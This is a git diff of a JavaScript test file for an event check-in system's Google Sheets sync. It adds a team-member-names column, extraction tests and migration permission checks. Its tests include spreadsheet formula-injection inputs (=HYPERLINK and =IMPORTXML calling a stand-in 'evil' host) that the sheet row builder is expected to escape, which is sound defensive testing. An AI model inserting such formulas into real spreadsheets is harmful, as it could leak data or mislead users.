@@ -19,6 +19,7 @@ import {
   SHEETS_HEADERS,
   buildSheetRow,
   computeSheetsBackoffMs,
+  extractTeamMemberNames,
   formatCheckinMethod,
   formatIstDateTime,
   isSheetsJobClaimable,
@@ -129,6 +130,7 @@ test("3. Google Sheets headers, worksheet name, IST conversion, and check-in met
     "Check-in Time (IST)",
     "Check-in Method",
     "Arrival Check-in UUID",
+    "Team Member Names",
   ]);
 
   // 2027-01-08T04:30:15Z == 2027-01-08 10:00:15 IST (+05:30)
@@ -166,7 +168,7 @@ test("4. Google Sheets row builder aggregates, keeps team name blank, and preven
     source: "spot",
   });
 
-  assert.equal(row.length, 9);
+  assert.equal(row.length, 10);
   assert.equal(row[0], "'=HYPERLINK(\"http://evil\")");
   assert.equal(row[1], "SRI27-1001");
   assert.equal(row[2], "reg-1, reg-2");
@@ -176,6 +178,7 @@ test("4. Google Sheets row builder aggregates, keeps team name blank, and preven
   assert.equal(row[6], "10:00:15");
   assert.equal(row[7], "Spot Registration");
   assert.equal(row[8], "arr-uuid-001");
+  assert.equal(row[9], ""); // Missing team member names remain blank
 });
 
 test("5. Google Sheets upsert planner prevents duplicates on retry and deduplicates batches", () => {
@@ -183,8 +186,8 @@ test("5. Google Sheets upsert planner prevents duplicates on retry and deduplica
     arrival_checkin_id: "uuid-existing",
     participant_name: "Updated Name",
     participant_code: "SRI27-1001",
-    registration_ids: "reg-1, reg-2",
-    event_names: "Codex, Coderush",
+    registration_ids: "reg-1",
+    event_names: "Codex",
     checked_in_at: "2027-01-08T04:30:00Z",
     source: "qr",
   });
@@ -201,6 +204,7 @@ test("5. Google Sheets upsert planner prevents duplicates on retry and deduplica
   const plan = planUpsertOperations(
     ["uuid-other", "uuid-existing"],
     [rowExisting, rowNew, rowNew],
+    ["reg-other", "reg-1"],
   );
 
   assert.equal(plan.updates.length, 1);
@@ -408,5 +412,79 @@ test("10. Mailer endpoint and participant-profile fail closed when SRISHTI_MAILE
   );
   assert.match(participantProfileTs, /if \(!secret\)[\s\S]*?status:\s*503/);
   assert.doesNotMatch(participantProfileTs, /if \(secret\)\s*\{\s*headers\[/);
+});
+
+test("11. Team Member Names extraction preserves same-name members and handles malformed JSONB", () => {
+  // Individual registration
+  assert.equal(extractTeamMemberNames([]), "");
+  assert.equal(extractTeamMemberNames(null), "");
+  assert.equal(extractTeamMemberNames(undefined), "");
+
+  // Two-member team (website shape)
+  assert.equal(
+    extractTeamMemberNames(
+      [{ name: "Rahul", email: "rahul@example.com", phone: "9000000001", roll: "CS01" }],
+    ),
+    "Rahul",
+  );
+
+  // Five-member team (spot shape with college)
+  assert.equal(
+    extractTeamMemberNames(
+      [
+        { name: "Amal", phone: "9000000001", college: "STC" },
+        { name: "Joel", phone: "9000000002", college: "GEC" },
+        { name: "Alan", phone: "9000000003", college: "STC" },
+        { name: "Nived", phone: "9000000004", college: "VIT" },
+      ],
+    ),
+    "Amal, Joel, Alan, Nived",
+  );
+
+  // Preserves teammate who shares leader's name AND teammates who share the same name
+  assert.equal(
+    extractTeamMemberNames([{ name: "Arun" }, { name: "Rahul" }, { name: "Rahul" }]),
+    "Arun, Rahul, Rahul",
+  );
+
+  // Malformed entries ignored safely
+  assert.equal(extractTeamMemberNames("not-an-array"), "");
+  assert.equal(extractTeamMemberNames({ name: "Rahul" }), "");
+  assert.equal(
+    extractTeamMemberNames(
+      [null, 42, "str", [], {}, { name: "   " }, { name: 123 }, { name: "  Meera  " }],
+    ),
+    "Meera",
+  );
+
+  // Formula injection protection on Column J
+  const row = buildSheetRow({
+    arrival_checkin_id: "arr-uuid-009",
+    participant_name: "Arun",
+    participant_code: "SRI27-1009",
+    registration_ids: "reg-9",
+    event_names: "CODEX",
+    team_member_names: "=IMPORTXML(\"http://evil\",\"//a\")",
+    checked_in_at: "2027-01-08T04:30:15Z",
+    source: "qr",
+  });
+  assert.equal(row[9], "'=IMPORTXML(\"http://evil\",\"//a\")");
+
+  // Additive migration preserves same-name members and enforces service_role-only access
+  const teamMembersMigration = fs.readFileSync(
+    path.join(
+      REPO_ROOT,
+      "supabase/migrations/20261231133000_add_team_member_names_to_sheets_sync.sql",
+    ),
+    "utf8",
+  );
+  assert.match(teamMembersMigration, /team_member_names TEXT/);
+  assert.match(teamMembersMigration, /jsonb_typeof\(r\.team_members\) = 'array'/);
+  assert.match(teamMembersMigration, /jsonb_typeof\(elem\.val\) = 'object'/);
+  // Must NOT exclude teammates who share the leader's name
+  assert.doesNotMatch(teamMembersMigration, /LOWER\(TRIM\(COALESCE\(p\.name, ''\)\)\)/);
+  assert.match(teamMembersMigration, /REVOKE ALL ON FUNCTION public\.fn_get_arrival_sheets_rows\(UUID\[\]\) FROM PUBLIC, anon, authenticated/);
+  assert.match(teamMembersMigration, /GRANT EXECUTE ON FUNCTION public\.fn_get_arrival_sheets_rows\(UUID\[\]\) TO service_role/);
+  assert.doesNotMatch(teamMembersMigration, /payment_amount|payment_reference|payment_status|payment_method/i);
 });
 
